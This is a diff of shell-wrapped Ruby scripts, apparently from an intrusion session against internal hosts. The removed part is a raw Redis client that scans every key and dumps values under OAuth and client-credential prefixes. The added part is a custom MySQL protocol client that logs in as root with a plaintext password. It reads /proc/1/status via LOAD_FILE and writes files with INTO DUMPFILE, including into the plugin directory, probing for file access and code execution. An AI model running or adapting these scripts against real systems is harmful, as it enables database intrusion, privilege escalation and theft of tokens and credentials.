@@ -1,68 +1,64 @@
-cat > /tmp/r8.rb <<'RB'
-require "socket"
-require "timeout"
-s = TCPSocket.new("10.235.174.131", 6379)
-def rr(s)
-  line = s.gets; return nil if line.nil?; t = line[0]; v = line[1..].strip
-  case t
-  when "+" then v
-  when "-" then "ERR:#{v}"
-  when ":" then v.to_i
-  when "$"; n = v.to_i; return nil if n < 0; s.read(n + 2)[0, n]
-  when "*"; n = v.to_i; a = []; n.times { a << rr(s) }; a
+cat > /tmp/mqlib.rb <<'RUBY'
+require "socket"; require "digest/sha1"
+class My
+  attr_reader :s
+  def initialize(host,port,user,pass)
+    @s=TCPSocket.new(host,port)
+    pkt,=rp; pos=1; e=pkt.index("\0",pos); @sv=pkt.byteslice(pos,e-pos); pos=e+1; pos+=4
+    seed1=pkt.byteslice(pos,8); pos+=8; pos+=1; pos+=2; pos+=1; pos+=2; pos+=2
+    alen=pkt.getbyte(pos); pos+=1; pos+=10
+    seed2=pkt.byteslice(pos,12); pos+=13; plugin=pkt.byteslice(pos,pkt.bytesize-pos).to_s.sub(/\0.*/,"")
+    seed=(seed1+seed2)[0,20]
+    h1=Digest::SHA1.digest(pass); h2=Digest::SHA1.digest(seed+Digest::SHA1.digest(h1))
+    scr=h1.bytes.zip(h2.bytes).map{|a,b| a^b}.pack("C*")
+    caps=0x00000001|0x00000004|0x00000200|0x00008000|0x00080000
+    wp([caps].pack("V")+[16777216].pack("V")+[33].pack("C")+("\0"*23)+user+"\0"+[20].pack("C")+scr+plugin+"\0",1)
+    pkt,=rp
+    raise "AUTH FAIL #{pkt.inspect}" unless pkt.getbyte(0)==0
+    @sv
+  end
+  def version; @sv; end
+  def rp
+    h=@s.read(4); return nil unless h && h.size==4
+    len=h[0].ord|(h[1].ord<<8)|(h[2].ord<<16); [@s.read(len), h[3].ord]
+  end
+  def wp(p,seq); len=p.bytesize; @s.write([len&0xff,(len>>8)&0xff,(len>>16)&0xff,seq].pack("C4")+p); end
+  def lenenc_str(p)
+    b=p.getbyte(0)
+    if b==0xfb; [nil,1]
+    elsif b==0xfc; l=p.getbyte(1)|(p.getbyte(2)<<8); [p.byteslice(3,l),3+l]
+    elsif b==0xfd; l=p.getbyte(1)|(p.getbyte(2)<<8)|(p.getbyte(3)<<16); [p.byteslice(4,l),4+l]
+    elsif b==0xfe; l=p.byteslice(1,8).unpack1("Q<"); [p.byteslice(9,l),9+l]
+    else [p.byteslice(1,b),1+b] end
+  end
+  def q(sql)
+    wp("\x03"+sql,0); pkt,=rp
+    return ["ERR", pkt.byteslice(3,pkt.bytesize-3)] if pkt.getbyte(0)==0xff
+    n=pkt.getbyte(0); n=pkt.getbyte(1)|(pkt.getbyte(2)<<8) if n==0xfc
+    n.times{ rp }; rp
+    rows=[]
+    loop{ p,=rp; break if p.nil?; break if p.getbyte(0)==0xfe && p.bytesize<9; off=0; row=[]; n.times{ v,adv=lenenc_str(p.byteslice(off,p.bytesize-off)); off+=adv; row<<v }; rows<<row }
+    rows
   end
 end
-def cmd(s, *a)
-  s.write("*#{a.size}\r\n" + a.map { |x| "$#{x.to_s.bytesize}\r\n#{x}\r\n" }.join)
-  rr(s)
+RUBY
+cat > /tmp/drv.rb <<'RUBY2'
+require "/tmp/mqlib.rb"
+$stdout.sync=true
+m=My.new("10.17.0.10",3306,"root",ENV["MQPASS"])
+puts "sv=#{m.version}"
+puts "privs: #{m.q("SELECT @@secure_file_priv, @@plugin_dir, @@datadir, @@version").inspect}"
+raw = m.q("SELECT HEX(LOAD_FILE('/proc/1/status'))")[0][0] || ""
+if raw && raw.size>0
+  puts "pid1 status uid/gid: " + ([raw].pack("H*").force_encoding("UTF-8").scrub("?")).to_s.lines.grep(/^Uid|^Gid/).join.strip
+else
+  puts "pid1 status: NULL"
 end
-# 1. classify all db0 keys
-cur = "0"; pref = Hash.new(0); samples = Hash.new { |h,k| h[k] = [] }
-loop do
-  r = cmd(s, "SCAN", cur, "COUNT", 2000)
-  cur = r[0]; r[1].each do |k|
-    p = k.include?(":") ? k.split(":", 2)[0] : k[0, 12]
-    pref[p] += 1
-    samples[p] << k if samples[p].size < 3
-  end
-  break if cur == "0"
-end
-puts "=== db0 distinct prefixes (top 40)"
-pref.sort_by { |k, v| -v }.first(40).each { |k, v| puts "#{v}\t#{k}" }
-puts "=== samples for interesting prefixes"
-["oauth", "client_credentials_permissions", "route-coreback-api-v1-organization", "def50200"].each do |p|
-  samples.each do |k, arr|
-    if k.start_with?(p)
-      puts "PREFIX #{k} (#{pref[k]}) samples=#{arr.inspect}"
-      arr.first(2).each do |kk|
-        t = cmd(s, "TYPE", kk)
-        v = t == "string" ? cmd(s, "GET", kk).to_s : nil
-        puts "  KEY #{kk} type=#{t} ttl=#{cmd(s,'TTL',kk)} len=#{v ? v.bytesize : -1}"
-        puts "  VAL #{v.inspect[0, 1200]}" if v
-        if t != "string"
-          puts "  KEYS #{cmd(s, 'KEYS', kk + '*').inspect[0,300]} keys? " 
-          puts "  LRANGE #{cmd(s,'LRANGE',kk,'0','5').inspect[0,500]}" if t == 'list'
-          puts "  HGETALL #{cmd(s,'HGETALL',kk).inspect[0,800]}" if t == 'hash'
-          puts "  SMEMBERS #{cmd(s,'SMEMBERS',kk).inspect[0,800]}" if t == 'set'
-        end
-      end
-    end
-  end
-end
-# 2. db1
-puts "=== db1"
-p cmd(s, "SELECT", "1")
-puts "dbsize=#{cmd(s,'DBSIZE')}"
-ks = cmd(s, "KEYS", "*")
-puts "keys=#{ks.inspect[0,800]}"
-(ks || []).first(5).each do |kk|
-  t = cmd(s, "TYPE", kk)
-  puts "KEY #{kk} type=#{t} ttl=#{cmd(s,'TTL',kk)}"
-  if t == 'string'
-    v = cmd(s, "GET", kk).to_s
-    puts "  len=#{v.bytesize} val=#{v.inspect[0,600]}"
-  end
-end
-s.close
-RB
-ruby /tmp/r8.rb
+puts "dump /tmp: " + m.q("SELECT 'artexp' INTO DUMPFILE '/tmp/zz_probe_c.txt'").inspect
+puts "read /tmp: " + m.q("SELECT HEX(LOAD_FILE('/tmp/zz_probe_c.txt'))").inspect
+puts "dump plugin: " + m.q("SELECT 'artexp' INTO DUMPFILE '/usr/lib/mysql/plugin/zz_probe_c.txt'").inspect
+puts "read plugin: " + m.q("SELECT HEX(LOAD_FILE('/usr/lib/mysql/plugin/zz_probe_c.txt'))").inspect
+puts "ls plugin via err: " + m.q("SELECT 1 INTO DUMPFILE '/usr/lib/mysql/plugin/zz_probe_c2.txt'").inspect
+RUBY2
+echo '=== mysql probes ==='
+MQPASS='35TcxkCT6B35cKKt' ruby /tmp/drv.rb
